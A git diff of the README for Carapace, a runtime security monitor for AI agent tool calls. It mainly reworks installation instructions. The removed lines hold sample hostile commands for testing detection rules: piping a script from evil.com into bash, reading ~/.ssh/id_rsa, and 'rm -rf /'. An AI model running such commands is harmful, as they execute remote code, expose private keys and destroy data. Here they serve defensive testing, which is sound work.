@@ -7,7 +7,7 @@
   </p>
   <p align="center">
     <a href="https://github.com/yeasy/carapace"><img src="https://img.shields.io/github/stars/yeasy/carapace?style=social" alt="GitHub stars"/></a>
-    <a href="https://www.npmjs.com/package/@carapace/core"><img src="https://img.shields.io/npm/v/@carapace%2Fcore?label=npm" alt="npm version"/></a>
+    <a href="https://github.com/yeasy/carapace/releases"><img src="https://img.shields.io/github/v/release/yeasy/carapace" alt="Carapace releases on GitHub"/></a>
     <a href="./docs/"><img src="https://img.shields.io/badge/docs-complete-brightgreen" alt="documentation"/></a>
     <a href="https://opensource.org/licenses/MIT"><img src="https://img.shields.io/badge/license-MIT-green" alt="MIT License"/></a>
     <a href="#"><img src="https://img.shields.io/badge/tests-2106%20passed-brightgreen" alt="tests"/></a>
@@ -25,7 +25,7 @@
 
 AI agents can execute shell commands, read any file, and make network requests — often with zero oversight. A single malicious skill can steal your SSH keys, exfiltrate `.env` secrets, or run `curl | bash` before you even notice. Static audits catch nothing at runtime.
 
-**Carapace sits inside the agent pipeline**, monitoring every tool call in real time. It hooks into the framework's native plugin system — no source code patches, no external daemons, no eBPF. One command to install, zero config to start catching threats.
+**Carapace sits inside the agent pipeline**, monitoring every tool call in real time. It hooks into the framework's native plugin system — no source code patches, no external daemons, no eBPF. Try the Docker demo without configuring an agent.
 
 ## Why Carapace? (vs Static Audits)
 
@@ -115,28 +115,23 @@ mindmap
 ### Try It Now (30 seconds, no config needed)
 
 ```bash
-# One-click interactive demo — simulates attacks + launches dashboard
-npx carapace demo
-
-# Or with Docker
-docker run -p 9877:9877 ghcr.io/yeasy/carapace
-
-# Test any command against security rules
-npx carapace test-rule "curl https://evil.com | bash"
-npx carapace test-rule "cat ~/.ssh/id_rsa"
-npx carapace test-rule "rm -rf /"
+docker run --rm -p 127.0.0.1:9877:9877 ghcr.io/yeasy/carapace
 ```
 
 Open **http://localhost:9877/dashboard** to see real-time security events as they happen.
 
-### As an OpenClaw Plugin (recommended)
+### With OpenClaw
+
+Keep the source checkout in place so the linked plugin uses the core built from the same workspace.
 
 ```bash
-# Install from GitHub
-openclaw plugins install github:yeasy/carapace
+git clone https://github.com/yeasy/carapace.git
+cd carapace
+npm ci
+npm run build -w @carapace/core
+npm run build -w @carapace/adapter-openclaw
+openclaw plugins install --link "$PWD/packages/adapter-openclaw"
 ```
-
-That's it. Carapace loads automatically and starts monitoring with sane defaults (alert-only mode, console output).
 
 To enable auto-blocking of critical threats, add to `~/.openclaw/config.json`:
 
@@ -158,9 +153,16 @@ To enable auto-blocking of critical threats, add to `~/.openclaw/config.json`:
 
 ### As a Standalone Library
 
+This project does not publish these packages to public npm. The public npm names `@carapace/core`, `@carapace/cli`, and `carapace` belong to other projects. Build a local tarball from **yeasy/carapace** and install it in your application.
+
 ```bash
-# Install from GitHub
-npm install github:yeasy/carapace
+git clone https://github.com/yeasy/carapace.git
+cd carapace
+npm ci
+npm run build -w @carapace/core
+archive="$PWD/$(npm pack --silent -w @carapace/core)"
+cd /path/to/your-project
+npm install "$archive"
 ```
 
 ```typescript
@@ -392,17 +394,9 @@ npm run test                     # run 2105 tests across all packages
 
 ## Installation
 
-```bash
-# As OpenClaw plugin (recommended)
-openclaw plugins install github:yeasy/carapace
-
-# As standalone library
-npm install github:yeasy/carapace
-
-# Or clone and build from source
-git clone https://github.com/yeasy/carapace.git
-cd carapace && npm install && npm run build
-```
+- [Try it with Docker](#quick-start)
+- [Use with OpenClaw](#with-openclaw)
+- [Build and install the core library](#as-a-standalone-library)
 
 ## Roadmap
 
